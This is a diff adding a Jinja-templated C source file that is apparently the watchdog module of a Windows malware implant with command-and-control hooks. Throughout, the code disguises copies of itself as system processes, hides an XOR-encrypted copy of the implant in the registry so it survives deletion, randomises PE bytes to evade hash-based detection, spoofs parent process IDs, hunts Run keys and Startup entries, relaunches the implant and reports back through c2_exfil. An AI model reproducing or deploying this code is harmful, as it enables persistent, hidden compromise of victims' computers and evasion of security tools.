@@ -1,0 +1,646 @@
+{% set _wd_persist = namespace(enabled=False, exe_name='MsMpEng', stable_dir='', stable_dir_fixed=False) %}
+{% for cap in config.capabilities %}
+{% if cap.name == "persistence" %}
+{% set _wd_persist.enabled = True %}
+{% if cap.exe_name is defined %}{% set _wd_persist.exe_name = cap.exe_name %}{% endif %}
+{% if cap.stable_dir is defined %}{% set _wd_persist.stable_dir = cap.stable_dir %}{% set _wd_persist.stable_dir_fixed = True %}{% endif %}
+{% endif %}
+{% endfor %}
+#include "mod_watchdog.h"
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+{% if _wd_persist.enabled %}
+#include "mod_persistence.h"
+{% endif %}
+
+#ifdef _WIN32
+#include <windows.h>
+#include <tlhelp32.h>
+#include <shlobj.h>
+#endif
+
+#include <stdio.h>
+#include <string.h>
+#include <stdlib.h>
+
+int mod_watchdog_init(void) { return 0; }
+void mod_watchdog_cleanup(void) {}
+
+#ifdef _WIN32
+
+#define WD_EVENT_NAME  "Global\\{{ config.transport_key_hex[12:28] }}"
+#define WD_MUTEX_NAME  "Global\\{{ config.transport_key_hex[28:44] }}"
+#define WD_CHECK_INTERVAL   {{ (mod.interval | default(10) | int) * 1000 }}
+#define WD_RELAUNCH_MIN     {{ (mod.delay_min | default(30) | int) * 1000 }}
+#define WD_RELAUNCH_MAX     {{ (mod.delay_max | default(120) | int) * 1000 }}
+#define WD_ORPHAN_TIMEOUT   {{ mod.orphan_ttl | default(86400) | int }}
+
+/* Registry path and value where the encrypted payload blob is stored. */
+#define WD_BLOB_KEY   "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\{{ config.transport_key_hex[:8] }}\\Data"
+#define WD_BLOB_VAL   "{{ config.transport_key_hex[16:24] }}"
+
+static const unsigned char _wd_key[] = "{{ config.transport_key_hex[:32] }}";
+#define _WD_KLEN 32
+
+static void _wd_xor(unsigned char *buf, DWORD sz) {
+    for (DWORD i = 0; i < sz; i++)
+        buf[i] ^= _wd_key[i % _WD_KLEN];
+}
+
+/* build-specific flag used to identify the watchdog monitor role in argv[1] */
+static const char *_wd_flag = "--{{ config.transport_key_hex[:8] }}";
+
+/* masquerade name for the watchdog copy */
+static const char *wd_masq_name  = "{{ mod.masq_name or 'conhost.exe' }}";
+/* masquerade name used when no stable path is available (fallback only) */
+static const char *wd_spawn_masq = "{{ mod.spawn_masq_name or 'dllhost.exe' }}";
+
+/* ---------------------------------------------------------------------------
+ * PE hash mutation
+ * Randomises DOS stub bytes [0x40, e_lfanew) — the PE loader ignores these —
+ * and appends 32–160 bytes of random overlay data.  The PE remains valid but
+ * produces a unique file hash on every call.  May realloc *pbuf; always
+ * updates *pfsz on success.
+ * --------------------------------------------------------------------------- */
+static void _wd_mutate_pe(unsigned char **pbuf, DWORD *pfsz) {
+    if (!pbuf || !*pbuf || !pfsz || *pfsz < 64) return;
+    unsigned char *buf = *pbuf;
+    DWORD fsz = *pfsz;
+
+    if (buf[0] != 'M' || buf[1] != 'Z') return;
+
+    DWORD enew = *(DWORD *)(buf + 0x3C);
+    if (enew < 0x40 || enew > 0x200 || enew >= fsz) enew = 0x40;
+
+    DWORD seed = GetTickCount() ^ (DWORD)(ULONG_PTR)pbuf ^ GetCurrentProcessId();
+
+    for (DWORD i = 0x40; i < enew; i++) {
+        seed = seed * 1664525u + 1013904223u;
+        buf[i] = (unsigned char)(seed >> 16);
+    }
+
+    seed = seed * 1664525u + 1013904223u;
+    DWORD overlay = 32 + (seed & 0x7F);
+    unsigned char *nb = (unsigned char *)realloc(buf, fsz + overlay);
+    if (!nb) return;
+    *pbuf = nb; buf = nb;
+    for (DWORD i = 0; i < overlay; i++) {
+        seed = seed * 1664525u + 1013904223u;
+        buf[fsz + i] = (unsigned char)(seed >> 24);
+    }
+    *pfsz = fsz + overlay;
+}
+
+/* ---------------------------------------------------------------------------
+ * PPID spoofing helpers
+ * --------------------------------------------------------------------------- */
+static DWORD _wd_find_spoof_pid(void) {
+    static const char * const _targets[] = { "explorer.exe", "svchost.exe", NULL };
+    HANDLE hs = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (hs == INVALID_HANDLE_VALUE) return 0;
+    PROCESSENTRY32 pe;
+    pe.dwSize = sizeof(pe);
+    DWORD spoof_pid = 0;
+    for (int t = 0; _targets[t] && !spoof_pid; t++) {
+        if (Process32First(hs, &pe)) {
+            do {
+                if (_stricmp(pe.szExeFile, _targets[t]) == 0) {
+                    HANDLE h = OpenProcess(PROCESS_CREATE_PROCESS, FALSE,
+                                           pe.th32ProcessID);
+                    if (h) { CloseHandle(h); spoof_pid = pe.th32ProcessID; break; }
+                }
+            } while (Process32Next(hs, &pe));
+        }
+    }
+    CloseHandle(hs);
+    return spoof_pid;
+}
+
+/* Spawn exe (or resolve from cmdline if exe==NULL) with a spoofed parent PID.
+   Falls back to plain CreateProcessA if PPID spoof fails.
+   Returns 1 on success, 0 on failure.  *out_pid receives the new PID. */
+static int _wd_create_process_spoofed(const char *exe, char *cmdline,
+                                       DWORD *out_pid) {
+    typedef BOOL (WINAPI *fnInitPTA)(LPPROC_THREAD_ATTRIBUTE_LIST,
+                                     DWORD, DWORD, PSIZE_T);
+    typedef BOOL (WINAPI *fnUpdPTA) (LPPROC_THREAD_ATTRIBUTE_LIST,
+                                     DWORD, DWORD_PTR, PVOID,
+                                     SIZE_T, PVOID, PSIZE_T);
+    typedef VOID (WINAPI *fnDelPTA) (LPPROC_THREAD_ATTRIBUTE_LIST);
+
+    HMODULE hk = GetModuleHandleA("kernel32.dll");
+    fnInitPTA pInit = (fnInitPTA)GetProcAddress(hk,
+                          "InitializeProcThreadAttributeList");
+    fnUpdPTA  pUpd  = (fnUpdPTA) GetProcAddress(hk,
+                          "UpdateProcThreadAttribute");
+    fnDelPTA  pDel  = (fnDelPTA) GetProcAddress(hk,
+                          "DeleteProcThreadAttributeList");
+
+    if (pInit && pUpd && pDel) {
+        DWORD spoof_pid = _wd_find_spoof_pid();
+        if (spoof_pid) {
+            HANDLE hParent = OpenProcess(PROCESS_CREATE_PROCESS, FALSE,
+                                         spoof_pid);
+            if (hParent) {
+                SIZE_T attr_sz = 0;
+                pInit(NULL, 1, 0, &attr_sz);
+                LPPROC_THREAD_ATTRIBUTE_LIST pAttr =
+                    (LPPROC_THREAD_ATTRIBUTE_LIST)HeapAlloc(
+                        GetProcessHeap(), 0, attr_sz);
+                BOOL attr_ok = pAttr
+                    && pInit(pAttr, 1, 0, &attr_sz)
+                    && pUpd(pAttr, 0,
+                            PROC_THREAD_ATTRIBUTE_PARENT_PROCESS,
+                            &hParent, sizeof(HANDLE), NULL, NULL);
+                if (attr_ok) {
+                    STARTUPINFOEXA siex;
+                    memset(&siex, 0, sizeof(siex));
+                    siex.StartupInfo.cb        = sizeof(siex);
+                    siex.StartupInfo.dwFlags   = STARTF_USESHOWWINDOW;
+                    siex.StartupInfo.wShowWindow = SW_HIDE;
+                    siex.lpAttributeList = pAttr;
+                    PROCESS_INFORMATION pi;
+                    memset(&pi, 0, sizeof(pi));
+                    BOOL ok = CreateProcessA(
+                        exe, cmdline, NULL, NULL, FALSE,
+                        CREATE_NO_WINDOW | EXTENDED_STARTUPINFO_PRESENT
+                        | DETACHED_PROCESS,
+                        NULL, NULL, (LPSTARTUPINFOA)&siex, &pi);
+                    pDel(pAttr);
+                    HeapFree(GetProcessHeap(), 0, pAttr);
+                    CloseHandle(hParent);
+                    if (ok) {
+                        if (out_pid) *out_pid = pi.dwProcessId;
+                        CloseHandle(pi.hThread);
+                        CloseHandle(pi.hProcess);
+                        return 1;
+                    }
+                } else {
+                    if (pAttr) { pDel(pAttr); HeapFree(GetProcessHeap(), 0, pAttr); }
+                    CloseHandle(hParent);
+                }
+            }
+        }
+    }
+
+    /* Fallback: plain CreateProcessA */
+    STARTUPINFOA si;
+    PROCESS_INFORMATION pi;
+    memset(&si, 0, sizeof(si));
+    si.cb = sizeof(si);
+    si.dwFlags = STARTF_USESHOWWINDOW;
+    si.wShowWindow = SW_HIDE;
+    memset(&pi, 0, sizeof(pi));
+    if (!CreateProcessA(exe, cmdline, NULL, NULL, FALSE,
+                        CREATE_NO_WINDOW | DETACHED_PROCESS,
+                        NULL, NULL, &si, &pi))
+        return 0;
+    if (out_pid) *out_pid = pi.dwProcessId;
+    CloseHandle(pi.hThread);
+    CloseHandle(pi.hProcess);
+    return 1;
+}
+
+{% if _wd_persist.enabled %}
+/* Compute the same stable path that mod_persistence uses.
+   Must mirror ensure_stable_copy() exactly — same algorithm, same result.
+   Returns "" (out[0]=='\0') if APPDATA cannot be resolved. */
+static void _wd_get_stable_path(char *out, int sz) {
+    char appdata[MAX_PATH];
+    if (!SUCCEEDED(SHGetFolderPathA(NULL, CSIDL_APPDATA, NULL, 0, appdata))) {
+        out[0] = '\0'; return;
+    }
+{% if _wd_persist.stable_dir_fixed %}
+    snprintf(out, sz, "%s\\{{ _wd_persist.stable_dir }}\\{{ _wd_persist.exe_name }}.exe",
+             appdata);
+{% else %}
+    /* Same FNV-1a machine-entropy path derivation as ensure_stable_copy() */
+    static const char * const _sv[] = {
+        "Google\\Update", "Mozilla\\Updates", "Adobe\\ARM",
+        "Microsoft\\Edge\\Application", "Dropbox\\Update",
+        "Microsoft\\OneDrive", "NVIDIA Corporation\\Installer2",
+        "Intel\\Wireless", "Realtek\\Audio", NULL
+    };
+    char _hn[128] = {0}, _un[128] = {0};
+    DWORD _hnsz = sizeof(_hn), _unsz = sizeof(_un);
+    GetComputerNameA(_hn, &_hnsz);
+    GetUserNameA(_un, &_unsz);
+    unsigned _h = 2166136261u;
+    for (char *_p = _hn; *_p; _p++) { _h ^= (unsigned char)*_p; _h *= 16777619u; }
+    for (char *_p = _un; *_p; _p++) { _h ^= (unsigned char)*_p; _h *= 16777619u; }
+    int _nc = 0; while (_sv[_nc]) _nc++;
+    snprintf(out, sz, "%s\\%s\\{{ _wd_persist.exe_name }}.exe",
+             appdata, _sv[_h % _nc]);
+{% endif %}
+}
+{% endif %}
+
+/* ---------------------------------------------------------------------------
+ * Payload registry helpers
+ * --------------------------------------------------------------------------- */
+
+/* Read src_path, XOR-encrypt it, and write the blob to the registry.
+   Always saves the ORIGINAL (pre-mutation) binary so the registry blob stays
+   decodable regardless of any on-disk mutation applied afterwards. */
+static void wd_save_payload(const char *src_path) {
+    HANDLE h = CreateFileA(src_path, GENERIC_READ, FILE_SHARE_READ,
+                           NULL, OPEN_EXISTING, 0, NULL);
+    if (h == INVALID_HANDLE_VALUE) return;
+    DWORD fsz = GetFileSize(h, NULL);
+    if (fsz == INVALID_FILE_SIZE || fsz < 64 || fsz > 64 * 1024 * 1024) {
+        CloseHandle(h); return;
+    }
+    unsigned char *buf = (unsigned char *)malloc(fsz);
+    if (!buf) { CloseHandle(h); return; }
+    DWORD rd = 0;
+    if (!ReadFile(h, buf, fsz, &rd, NULL) || rd != fsz) {
+        free(buf); CloseHandle(h); return;
+    }
+    CloseHandle(h);
+
+    _wd_xor(buf, fsz);
+
+    HKEY hk;
+    if (RegCreateKeyExA(HKEY_CURRENT_USER, WD_BLOB_KEY,
+                        0, NULL, REG_OPTION_NON_VOLATILE,
+                        KEY_SET_VALUE, NULL, &hk, NULL) == ERROR_SUCCESS) {
+        RegSetValueExA(hk, WD_BLOB_VAL, 0, REG_BINARY, buf, fsz);
+        RegCloseKey(hk);
+    }
+    free(buf);
+}
+
+/* Decrypt the registry blob, mutate it, write to the best available path,
+   and launch with PPID spoof.  Prefers writing to stable_path so existing
+   persistence entries remain valid without requiring any re-registration.
+   Falls back to a temp path when stable_path cannot be determined. */
+static int wd_exec_from_payload(DWORD *out_pid) {
+    HKEY hk;
+    if (RegOpenKeyExA(HKEY_CURRENT_USER, WD_BLOB_KEY,
+                      0, KEY_READ, &hk) != ERROR_SUCCESS) return 0;
+
+    DWORD fsz = 0, type = 0;
+    if (RegQueryValueExA(hk, WD_BLOB_VAL, NULL, &type, NULL, &fsz) != ERROR_SUCCESS
+            || type != REG_BINARY || fsz < 64) {
+        RegCloseKey(hk); return 0;
+    }
+    unsigned char *buf = (unsigned char *)malloc(fsz);
+    if (!buf) { RegCloseKey(hk); return 0; }
+    if (RegQueryValueExA(hk, WD_BLOB_VAL, NULL, NULL, buf, &fsz) != ERROR_SUCCESS) {
+        free(buf); RegCloseKey(hk); return 0;
+    }
+    RegCloseKey(hk);
+
+    _wd_xor(buf, fsz);
+
+    /* Mutate so every restore attempt produces a unique file hash. */
+    _wd_mutate_pe(&buf, &fsz);
+
+    /* Prefer the stable persistence path: all existing persistence entries
+       already point here, so no re-registration is needed for those entries. */
+    char target_path[MAX_PATH] = {0};
+{% if _wd_persist.enabled %}
+    _wd_get_stable_path(target_path, MAX_PATH);
+    if (target_path[0]) {
+        /* Ensure the directory exists */
+        char dir[MAX_PATH];
+        strncpy(dir, target_path, MAX_PATH - 1);
+        char *last_sep = strrchr(dir, '\\');
+        if (last_sep) { *last_sep = '\0'; CreateDirectoryA(dir, NULL); }
+    }
+{% endif %}
+    if (!target_path[0]) {
+        char tmp_dir[MAX_PATH];
+        GetTempPathA(MAX_PATH, tmp_dir);
+        snprintf(target_path, MAX_PATH, "%s%s", tmp_dir, wd_spawn_masq);
+    }
+
+    HANDLE h = CreateFileA(target_path, GENERIC_WRITE, 0, NULL,
+                           CREATE_ALWAYS,
+                           FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM, NULL);
+    if (h == INVALID_HANDLE_VALUE) { free(buf); return 0; }
+    DWORD wr = 0;
+    BOOL ok = WriteFile(h, buf, fsz, &wr, NULL);
+    CloseHandle(h);
+    free(buf);
+
+    if (!ok || wr != fsz) { DeleteFileA(target_path); return 0; }
+
+    DWORD new_pid = 0;
+    if (!_wd_create_process_spoofed(target_path, NULL, &new_pid)) {
+        DeleteFileA(target_path);
+        return 0;
+    }
+    if (out_pid) *out_pid = new_pid;
+
+{% if _wd_persist.enabled %}
+    /* Re-register only the compiled-in persistence methods.
+       Sleep briefly so the new process is past its startup before we also
+       touch the same registry keys from the watchdog process. */
+    Sleep(1500);
+    mod_persistence_update_stable_path(target_path);
+{% endif %}
+
+    return 1;
+}
+
+static HANDLE g_wd_shutdown_event = NULL;
+static HANDLE g_wd_thread = NULL;
+static DWORD  g_wd_child_pid = 0;
+
+
+static DWORD wd_find_parent_pid(void) {
+    return GetCurrentProcessId();
+}
+
+static int wd_process_alive(DWORD pid) {
+    HANDLE h = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, pid);
+    if (!h) return 0;
+    DWORD code = 0;
+    GetExitCodeProcess(h, &code);
+    CloseHandle(h);
+    return (code == STILL_ACTIVE) ? 1 : 0;
+}
+
+static void wd_spawn_watchdog(void) {
+    HANDLE mutex = OpenMutexA(MUTEX_ALL_ACCESS, FALSE, WD_MUTEX_NAME);
+    if (mutex) {
+        CloseHandle(mutex);
+        return;
+    }
+
+    char self_path[MAX_PATH];
+    GetModuleFileNameA(NULL, self_path, MAX_PATH);
+
+    /* Read self into memory */
+    HANDLE hr = CreateFileA(self_path, GENERIC_READ, FILE_SHARE_READ,
+                            NULL, OPEN_EXISTING, 0, NULL);
+    if (hr == INVALID_HANDLE_VALUE) return;
+    DWORD fsz = GetFileSize(hr, NULL);
+    if (fsz == INVALID_FILE_SIZE || fsz < 64 || fsz > 64 * 1024 * 1024) {
+        CloseHandle(hr); return;
+    }
+    unsigned char *wdbuf = (unsigned char *)malloc(fsz);
+    if (!wdbuf) { CloseHandle(hr); return; }
+    DWORD rd = 0;
+    if (!ReadFile(hr, wdbuf, fsz, &rd, NULL) || rd != fsz) {
+        free(wdbuf); CloseHandle(hr); return;
+    }
+    CloseHandle(hr);
+
+    /* Save the clean original to the registry before mutating. */
+    wd_save_payload(self_path);
+
+    /* Mutate before writing to disk so the watchdog copy has a unique hash. */
+    _wd_mutate_pe(&wdbuf, &fsz);
+
+    char tmp_dir[MAX_PATH], wd_path[MAX_PATH];
+    GetTempPathA(MAX_PATH, tmp_dir);
+    snprintf(wd_path, MAX_PATH, "%s%s", tmp_dir, wd_masq_name);
+
+    HANDLE hw = CreateFileA(wd_path, GENERIC_WRITE, 0, NULL,
+                            CREATE_ALWAYS,
+                            FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM, NULL);
+    if (hw == INVALID_HANDLE_VALUE) { free(wdbuf); return; }
+    DWORD wr = 0;
+    WriteFile(hw, wdbuf, fsz, &wr, NULL);
+    CloseHandle(hw);
+    free(wdbuf);
+
+    char cmdline[MAX_PATH * 2 + 64];
+    snprintf(cmdline, sizeof(cmdline), "\"%s\" %s %lu \"%s\"",
+             wd_path, _wd_flag, GetCurrentProcessId(), self_path);
+
+    DWORD wd_pid = 0;
+    if (_wd_create_process_spoofed(NULL, cmdline, &wd_pid)) {
+        g_wd_child_pid = wd_pid;
+        char msg[128];
+        int n = snprintf(msg, sizeof(msg),
+            "[+] Watchdog spawned as %s (PID %lu)\n", wd_masq_name, g_wd_child_pid);
+        c2_exfil("WATCHDOG", msg, n);
+    }
+}
+
+/* watchdog mode entry — called when argv[1] matches the build-specific monitor flag */
+
+void watchdog_monitor_mode(DWORD parent_pid, const char *orig_hint) {
+    HANDLE mutex = CreateMutexA(NULL, FALSE, WD_MUTEX_NAME);
+
+    HANDLE shutdown_evt = OpenEventA(EVENT_ALL_ACCESS, FALSE, WD_EVENT_NAME);
+
+    DWORD start_time = GetTickCount();
+    char self_path[MAX_PATH];
+    GetModuleFileNameA(NULL, self_path, MAX_PATH);
+
+    while (1) {
+        /* check graceful shutdown signal */
+        if (shutdown_evt) {
+            if (WaitForSingleObject(shutdown_evt, 0) == WAIT_OBJECT_0) {
+                break;
+            }
+        }
+
+        if (wd_process_alive(parent_pid)) {
+            start_time = GetTickCount();
+            Sleep(WD_CHECK_INTERVAL);
+            continue;
+        }
+
+        /* parent is dead — check orphan timeout */
+        DWORD elapsed = (GetTickCount() - start_time) / 1000;
+        if (elapsed > WD_ORPHAN_TIMEOUT) {
+            DeleteFileA(self_path);
+            break;
+        }
+
+        /* random wait before re-launch */
+        srand(GetTickCount());
+        DWORD wait = WD_RELAUNCH_MIN +
+                     (rand() % (WD_RELAUNCH_MAX - WD_RELAUNCH_MIN));
+        Sleep(wait);
+
+        /* double-check parent is still dead */
+        if (wd_process_alive(parent_pid)) continue;
+
+        /* Primary: restore from encrypted registry blob — survives file deletion */
+        {
+            DWORD recovered_pid = 0;
+            if (wd_exec_from_payload(&recovered_pid)) {
+                parent_pid = recovered_pid;
+                start_time = GetTickCount();
+                Sleep(WD_CHECK_INTERVAL);
+                continue;
+            }
+        }
+
+        /* Fallback: read the original path hint or search persistence locations */
+        char orig_path[MAX_PATH] = {0};
+
+        if (orig_hint && orig_hint[0] &&
+            GetFileAttributesA(orig_hint) != INVALID_FILE_ATTRIBUTES) {
+            strncpy(orig_path, orig_hint, MAX_PATH - 1);
+        }
+
+{% if _wd_persist.enabled %}
+        HKEY hKey;
+        if (!orig_path[0] && RegOpenKeyExA(HKEY_CURRENT_USER,
+                "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+                0, KEY_READ, &hKey) == ERROR_SUCCESS) {
+            char name[256];
+            DWORD name_sz, val_sz, type, idx = 0;
+            char val[MAX_PATH];
+            while (1) {
+                name_sz = sizeof(name);
+                val_sz = sizeof(val);
+                if (RegEnumValueA(hKey, idx++, name, &name_sz,
+                                  NULL, &type, (LPBYTE)val, &val_sz) != ERROR_SUCCESS)
+                    break;
+                if (type == REG_SZ && strstr(val, "{{ _wd_persist.exe_name }}") != NULL) {
+                    char *p = val;
+                    if (*p == '"') p++;
+                    char *end = strchr(p, '"');
+                    if (end) *end = '\0';
+                    strncpy(orig_path, p, MAX_PATH - 1);
+                    break;
+                }
+            }
+            RegCloseKey(hKey);
+        }
+{% endif %}
+
+        if (!orig_path[0]) {
+            char startup[MAX_PATH];
+            SHGetFolderPathA(NULL, CSIDL_STARTUP, NULL, 0, startup);
+            WIN32_FIND_DATAA fd;
+            char pat[MAX_PATH];
+            snprintf(pat, MAX_PATH, "%s\\*.exe", startup);
+            HANDLE hf = FindFirstFileA(pat, &fd);
+            if (hf != INVALID_HANDLE_VALUE) {
+                snprintf(orig_path, MAX_PATH, "%s\\%s", startup, fd.cFileName);
+                FindClose(hf);
+            }
+        }
+
+        if (!orig_path[0] ||
+            GetFileAttributesA(orig_path) == INVALID_FILE_ATTRIBUTES)
+            goto _wd_next;
+
+        {
+            /* Read orig_path → mutate → write to stable_path → PPID spoof */
+            HANDLE hf = CreateFileA(orig_path, GENERIC_READ, FILE_SHARE_READ,
+                                    NULL, OPEN_EXISTING, 0, NULL);
+            if (hf == INVALID_HANDLE_VALUE) goto _wd_next;
+            DWORD fsz = GetFileSize(hf, NULL);
+            if (fsz == INVALID_FILE_SIZE || fsz < 64 || fsz > 64 * 1024 * 1024) {
+                CloseHandle(hf); goto _wd_next;
+            }
+            unsigned char *fbuf = (unsigned char *)malloc(fsz);
+            if (!fbuf) { CloseHandle(hf); goto _wd_next; }
+            DWORD rd2 = 0;
+            if (!ReadFile(hf, fbuf, fsz, &rd2, NULL) || rd2 != fsz) {
+                free(fbuf); CloseHandle(hf); goto _wd_next;
+            }
+            CloseHandle(hf);
+
+            _wd_mutate_pe(&fbuf, &fsz);
+
+            char fallback_target[MAX_PATH] = {0};
+{% if _wd_persist.enabled %}
+            _wd_get_stable_path(fallback_target, MAX_PATH);
+            if (fallback_target[0]) {
+                char fdir[MAX_PATH];
+                strncpy(fdir, fallback_target, MAX_PATH - 1);
+                char *ls = strrchr(fdir, '\\');
+                if (ls) { *ls = '\0'; CreateDirectoryA(fdir, NULL); }
+            }
+{% endif %}
+            if (!fallback_target[0]) {
+                char tmp_dir2[MAX_PATH];
+                GetTempPathA(MAX_PATH, tmp_dir2);
+                snprintf(fallback_target, MAX_PATH, "%s%s", tmp_dir2, wd_spawn_masq);
+            }
+
+            HANDLE hw2 = CreateFileA(fallback_target, GENERIC_WRITE, 0, NULL,
+                                     CREATE_ALWAYS,
+                                     FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM, NULL);
+            if (hw2 == INVALID_HANDLE_VALUE) { free(fbuf); goto _wd_next; }
+            DWORD wr2 = 0;
+            BOOL ok2 = WriteFile(hw2, fbuf, fsz, &wr2, NULL);
+            CloseHandle(hw2);
+            free(fbuf);
+            if (!ok2 || wr2 != fsz) { DeleteFileA(fallback_target); goto _wd_next; }
+
+            DWORD new_pid2 = 0;
+            if (_wd_create_process_spoofed(fallback_target, NULL, &new_pid2)) {
+                parent_pid = new_pid2;
+                start_time = GetTickCount();
+{% if _wd_persist.enabled %}
+                Sleep(1500);
+                mod_persistence_update_stable_path(fallback_target);
+{% endif %}
+            } else {
+                DeleteFileA(fallback_target);
+            }
+        }
+
+_wd_next:
+        Sleep(WD_CHECK_INTERVAL);
+    }
+
+    if (shutdown_evt) CloseHandle(shutdown_evt);
+    if (mutex) { ReleaseMutex(mutex); CloseHandle(mutex); }
+    DeleteFileA(self_path);
+    ExitProcess(0);
+}
+
+static void wd_stop_watchdog(void) {
+    g_wd_shutdown_event = CreateEventA(NULL, TRUE, FALSE, WD_EVENT_NAME);
+    if (g_wd_shutdown_event) {
+        SetEvent(g_wd_shutdown_event);
+        Sleep(1000);
+        CloseHandle(g_wd_shutdown_event);
+        g_wd_shutdown_event = NULL;
+    }
+
+    if (g_wd_child_pid) {
+        HANDLE h = OpenProcess(PROCESS_TERMINATE, FALSE, g_wd_child_pid);
+        if (h) {
+            TerminateProcess(h, 0);
+            CloseHandle(h);
+        }
+        g_wd_child_pid = 0;
+    }
+}
+
+#endif /* _WIN32 */
+
+int mod_watchdog_tick(const char *host, int port) {
+    (void)host; (void)port;
+#ifdef _WIN32
+    static int spawned = 0;
+    if (!spawned) {
+        wd_spawn_watchdog();
+        spawned = 1;
+    }
+#endif
+    return 0;
+}
+
+int mod_watchdog_trigger(const char *host, int port) {
+    (void)host; (void)port;
+#ifdef _WIN32
+    const char *arg = c2_cmd_get_arg();
+    if (arg && strcmp(arg, "watchdog:stop") == 0) {
+        wd_stop_watchdog();
+        c2_exfil("WATCHDOG", "[+] Watchdog stopped\n", 21);
+    } else if (arg && strcmp(arg, "watchdog:status") == 0) {
+        char msg[128];
+        int n = snprintf(msg, sizeof(msg),
+            "[*] Watchdog PID: %lu, alive: %s\n",
+            g_wd_child_pid,
+            g_wd_child_pid && wd_process_alive(g_wd_child_pid) ? "yes" : "no");
+        c2_exfil("WATCHDOG", msg, n);
+    }
+#endif
+    return 0;
+}
